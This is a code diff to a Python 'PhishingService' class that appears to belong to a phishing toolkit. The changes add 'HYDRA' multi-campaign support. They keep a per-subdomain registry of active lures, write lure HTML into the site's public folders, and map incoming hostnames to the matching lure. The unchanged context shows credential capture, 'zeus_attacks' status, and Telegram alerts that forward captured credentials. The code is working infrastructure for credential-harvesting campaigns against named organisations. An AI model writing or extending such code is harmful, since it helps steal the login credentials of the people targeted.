@@ -27,12 +27,16 @@ class PhishingService:
             "lure_url": None,
             "target_url": None
         }
+        # Project HYDRA MULTI-HEAD: Campaign Registry
+        # Maps subdomain -> Campaign Data
+        self.campaigns: Dict[str, Dict[str, Any]] = {}
         
     def restore_state(self, config_service: Any):
         """Restores mission state from config."""
         self.active_mission["status"] = config_service.get("active_mission_status", "idle")
         self.active_mission["lure_url"] = config_service.get("active_mission_lure", None)
         self.active_mission["target_url"] = config_service.get("active_mission_target", None)
+        self._load_campaigns() # Restore HYDRA Registry
         logging.info(f"[*] PhishingService: State restored ({self.active_mission['status']})")
 
     def set_mission_state(self, status: str, lure_url: str = None, target_url: str = None):
@@ -61,8 +65,32 @@ class PhishingService:
             extraction["ts"] = datetime.now().isoformat()
         self.ragnarok_extractions.append(extraction)
         logging.info(f"[+] ⚡️ PhishingService: Autonomous extraction stored.")
+        
+    def _save_campaigns(self):
+        """Persists the campaign registry to disk (Production Persistence)."""
+        import json
+        try:
+             app_base = Path(__file__).parent.parent.parent
+             reg_file = app_base / "campaign_registry.json"
+             with open(reg_file, 'w') as f:
+                 json.dump(self.campaigns, f, indent=4)
+        except Exception as e:
+             logging.error(f"HYDRA: Failed to save registry: {e}")
 
-    def deploy_custom_lure(self, html: str, bypass_instance: Any, target_context: Optional[Dict[str, Any]] = None) -> str:
+    def _load_campaigns(self):
+        """Hydrates campaign registry from disk."""
+        import json
+        try:
+             app_base = Path(__file__).parent.parent.parent
+             reg_file = app_base / "campaign_registry.json"
+             if reg_file.exists():
+                 with open(reg_file, 'r') as f:
+                     self.campaigns = json.load(f)
+                 logging.info(f"[*] HYDRA: Restored {len(self.campaigns)} active campaigns.")
+        except Exception as e:
+             logging.error(f"HYDRA: Failed to load registry: {e}")
+
+    def deploy_custom_lure(self, html: str, bypass_instance: Any, target_context: Optional[Dict[str, Any]] = None, filename: str = None, subdomain: str = None) -> str:
         """
         Orchestrates the instrumentation and deployment of a custom lure.
         
@@ -76,12 +104,23 @@ class PhishingService:
         logging.info("[*] 🚀 PhishingService: Deploying custom lure...")
 
         from src.application.hub import hub # Local import to avoid cycle
+        from src.application.hub import hub # Local import to avoid cycle
+        
+        # Determine Lure Filename and URL
+        from werkzeug.utils import secure_filename
+        if filename:
+             safe_name = secure_filename(filename)
+             if not safe_name.endswith(".html"): safe_name += ".html"
+        else:
+             safe_name = "custom_lure.html"
+             
+        lure_url = f"/{safe_name}"
+
         if hub.config.get("performance_debug_mode", False):
             logging.warning("[*] 🔥 PhishingService: [DEBUG_MODE] Skipping all domain instrumentations.")
-            lure_url = "/custom_lure.html"
             base_path = Path(__file__).parent.parent.parent
             for folder in ['public', 'dist']:
-                target = base_path / 'src' / 'web' / 'client' / folder / 'custom_lure.html'
+                target = base_path / 'src' / 'web' / 'client' / folder / safe_name
                 if target.parent.exists():
                     with open(target, 'w', encoding='utf-8') as f:
                         f.write(html)
@@ -139,9 +178,57 @@ class PhishingService:
                 with open(target, 'w', encoding='utf-8') as f:
                     f.write(final_html)
         
-        lure_url = "/custom_lure.html"
+        # 5. Persistence & Multi-Head Registration
+        base_path = Path(__file__).parent.parent.parent
+        
+        # If Subdomain provided (HYDRA MULTI-HEAD)
+        if subdomain:
+             # Sanitize subdomain
+             safe_sub = "".join(c for c in subdomain if c.isalnum() or c in "-").lower()
+             lure_path = f"lures/{safe_sub}.html"
+             
+             # Create lures directory if needed
+             lures_dir = base_path / 'src' / 'web' / 'client' / 'public' / 'lures'
+             lures_dir.mkdir(exist_ok=True, parents=True)
+             
+             target = lures_dir / f"{safe_sub}.html"
+             with open(target, 'w', encoding='utf-8') as f:
+                 f.write(final_html)
+                 
+             # Register Campaign
+             self.campaigns[safe_sub] = {
+                 "subdomain": safe_sub,
+                 "lure_path": f"/lures/{safe_sub}.html",
+                 "target": target_context.get("company", "Unknown") if target_context else "Custom",
+                 "status": "active",
+                 "created_at": datetime.now().isoformat()
+             }
+             lure_url = f"http://{safe_sub}.YOUR_DOMAIN.com" # Conceptual
+             logging.info(f"[*] HYDRA: Registered campaign '{safe_sub}' -> {lure_path}")
+             self._save_campaigns() # Persist State
+             return lure_url
+
+        # Legacy / Single Mode
+        for folder in ['public', 'dist']:
+            target = base_path / 'src' / 'web' / 'client' / folder / safe_name
+            if target.parent.exists():
+                with open(target, 'w', encoding='utf-8') as f:
+                    f.write(final_html)
+        
         self.set_mission_state("active", lure_url=lure_url)
         return lure_url
+
+    def get_campaign_for_subdomain(self, host: str) -> Optional[str]:
+        """Resolves a hostname to a lure path."""
+        # host = "bdo.dissectx.com" -> subdomain = "bdo"
+        try:
+             parts = host.split('.')
+             if len(parts) >= 3: # subdomain.domain.tld
+                 sub = parts[0]
+                 if sub in self.campaigns:
+                     return self.campaigns[sub]["lure_path"]
+        except: pass
+        return None
 
     def capture_credential(self, username: str = None, password: str = None, source: str = "UNKNOWN", fields: Dict[str, Any] = None):
         """Standardizes and stores a new captured credential."""
@@ -255,8 +342,9 @@ class PhishingService:
         return {
             "zeus_attacks": self.zeus.get_status(),
             "hydra_health": self.hydra.check_health(),
-            "active_lures_count": len(self.active_lures),
-            "total_captured": len(self.captured_credentials)
+            "active_lures_count": len(self.active_lures) + len(self.campaigns),
+            "total_captured": len(self.captured_credentials),
+            "campaigns": self.campaigns
         }
 
     def _send_telegram_alert(self, cred: Dict[str, Any]):
